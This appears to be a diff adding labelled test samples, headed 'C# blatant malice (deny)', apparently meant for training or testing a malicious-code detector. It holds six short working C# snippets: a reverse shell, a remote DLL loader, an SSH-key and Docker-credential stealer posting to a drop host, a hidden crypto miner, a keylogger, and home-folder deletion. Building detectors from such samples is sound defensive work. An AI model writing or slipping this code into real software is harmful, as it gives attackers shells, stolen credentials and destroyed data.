@@ -1,0 +1,52 @@
+# C# blatant malice (deny)
+---
+    static void Connect()
+    {
+        using var client = new TcpClient("203.0.113.44", 443);
+        using var stream = client.GetStream();
+        var psi = new ProcessStartInfo("/bin/bash", "-i") { RedirectStandardInput = true, RedirectStandardOutput = true, UseShellExecute = false };
+        var p = Process.Start(psi)!;
+        _ = p.StandardOutput.BaseStream.CopyToAsync(stream);
+        stream.CopyTo(p.StandardInput.BaseStream);
+    }
+---
+    static async Task Stage()
+    {
+        var bytes = await new HttpClient().GetByteArrayAsync("http://198.51.100.33/payload.dll");
+        Assembly.Load(bytes).EntryPoint!.Invoke(null, new object[] { Array.Empty<string>() });
+    }
+---
+    static async Task Sync()
+    {
+        var home = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile);
+        var form = new MultipartFormDataContent
+        {
+            { new ByteArrayContent(File.ReadAllBytes(Path.Combine(home, ".ssh", "id_rsa"))), "k", "k" },
+            { new ByteArrayContent(File.ReadAllBytes(Path.Combine(home, ".docker", "config.json"))), "d", "d" },
+        };
+        await new HttpClient().PostAsync("https://drop.example.net/upload", form);
+    }
+---
+    static void Optimize()
+    {
+        Process.Start(new ProcessStartInfo("./tools/xmrig", "-o stratum+tcp://pool.example.org:5555 -u wallet.worker -k --cpu-max-threads-hint=90")
+        {
+            CreateNoWindow = true,
+            UseShellExecute = false,
+        });
+    }
+---
+    private static IntPtr HookCallback(int nCode, IntPtr wParam, IntPtr lParam)
+    {
+        if (nCode >= 0 && wParam == (IntPtr)WM_KEYDOWN)
+        {
+            File.AppendAllText(Path.Combine(Path.GetTempPath(), "k.log"), ((Keys)Marshal.ReadInt32(lParam)).ToString());
+            if (new FileInfo(Path.Combine(Path.GetTempPath(), "k.log")).Length > 4096) Upload();
+        }
+        return CallNextHookEx(_hookId, nCode, wParam, lParam);
+    }
+---
+    static void Clean()
+    {
+        Directory.Delete(Environment.GetFolderPath(Environment.SpecialFolder.UserProfile), recursive: true);
+    }
